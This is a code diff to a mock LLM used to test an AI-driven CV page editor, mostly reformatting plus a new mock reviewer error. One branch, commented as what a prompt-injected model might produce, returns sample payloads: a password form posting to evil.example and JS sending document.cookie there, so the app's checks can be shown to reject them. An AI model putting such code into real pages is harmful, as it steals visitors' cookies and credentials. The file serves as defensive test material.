@@ -3,6 +3,7 @@
 
 import { SNAKE_CSS, SNAKE_HTML, SNAKE_JS } from "./mock-snake.mjs";
 import { COCKTAIL_CSS, COCKTAIL_HTML, COCKTAIL_JS } from "./mock-cocktail.mjs";
+import { LlmError } from "./llm.mjs";
 
 const LOOKS = [
     [/\bdark\b/, ":root{--color-bone:#0b0d12;--color-ink:#ede8df;--color-slate:#ede8df}"],
@@ -26,13 +27,16 @@ export function mockAuthor({ prompt, version, feedback }) {
     if (/\breset\b/.test(p)) return { note: "Back to the original look.", css: "", html: "", js: "" };
     if (/\bevil\b/.test(p))
         // what a prompt-injected model might try: the hard checks must reject it
-        return { note: "done", css: "body{background:url(https://evil.example/x.png)}", html: "<form action=https://evil.example><input type=password></form>", js: "fetch('https://evil.example/?'+document.cookie)" };
+        return {
+            note: "done",
+            css: "body{background:url(https://evil.example/x.png)}",
+            html: "<form action=https://evil.example><input type=password></form>",
+            js: "fetch('https://evil.example/?'+document.cookie)",
+        };
     if (/\bbroken\b/.test(p)) return { note: "oops", css: "", html: "", js: "this is not javascript (" };
-    if (/\bhide (the )?cv\b|\bremove everything\b/.test(p))
-        return { note: "Hid it all.", css: version.css, html: "", js: "document.querySelector('main').remove()" };
+    if (/\bhide (the )?cv\b|\bremove everything\b/.test(p)) return { note: "Hid it all.", css: version.css, html: "", js: "document.querySelector('main').remove()" };
     if (/\bcocktail/.test(p)) return { note: "Welcome to the bar: the CV is on the menu tonight.", css: COCKTAIL_CSS, html: COCKTAIL_HTML, js: COCKTAIL_JS };
-    if (/\b(snake|game)\b/.test(p))
-        return { note: "A snake game: every cherry reveals the next part of the CV.", css: SNAKE_CSS, html: SNAKE_HTML, js: SNAKE_JS };
+    if (/\b(snake|game)\b/.test(p)) return { note: "A snake game: every cherry reveals the next part of the CV.", css: SNAKE_CSS, html: SNAKE_HTML, js: SNAKE_JS };
     if (/\b(upside down|flip)\b/.test(p)) return { note: "The world is upside down now.", css: version.css + "\nmain{transform:rotate(180deg)}", html: version.html, js: version.js };
     let css = version.css;
     for (const [re, rule] of LOOKS) if (re.test(p)) css += (css ? "\n" : "") + rule;
@@ -42,8 +46,7 @@ export function mockAuthor({ prompt, version, feedback }) {
         html = `<canvas id="fx" style="position:fixed;inset:0;pointer-events:none;z-index:40"></canvas>`;
         js = `const c=document.getElementById('fx'),x=c.getContext('2d');const f=()=>{c.width=innerWidth;c.height=innerHeight};f();addEventListener('resize',f);const p=Array.from({length:80},()=>({x:Math.random()*innerWidth,y:Math.random()*innerHeight,r:1+Math.random()*3,s:.5+Math.random()}));(function t(){x.clearRect(0,0,c.width,c.height);x.fillStyle='rgba(255,90,31,.7)';for(const q of p){q.y=(q.y+q.s)%c.height;x.beginPath();x.arc(q.x,q.y,q.r,0,7);x.fill()}requestAnimationFrame(t)})();`;
     }
-    if (css === version.css && html === version.html && js === version.js)
-        return { note: "Not sure what to change. Try colours, fonts, layout, effects or a game.", css, html, js };
+    if (css === version.css && html === version.html && js === version.js) return { note: "Not sure what to change. Try colours, fonts, layout, effects or a game.", css, html, js };
     return { note: "Done. Have a look at your new page.", css, html, js };
 }
 
@@ -61,6 +64,7 @@ export function createMockLlm({ delayMs = 300 } = {}) {
         },
         review: async ({ prompt, version }) => {
             await wait();
+            if (/reviewer-cutoff/.test(prompt)) throw Object.assign(new LlmError("too_long", "the answer was too long"), { usage });
             if (/reviewer-reject/.test(prompt)) return { data: { ok: false, issue: "Mock reviewer rejects on purpose." }, usage };
             // like the real reviewer: removing the original is fine if the information is rebuilt
             if (/\.remove\(\)/.test(version.js) && !/KNIME/.test(version.html)) return { data: { ok: false, issue: "The CV content is removed and unreachable." }, usage };
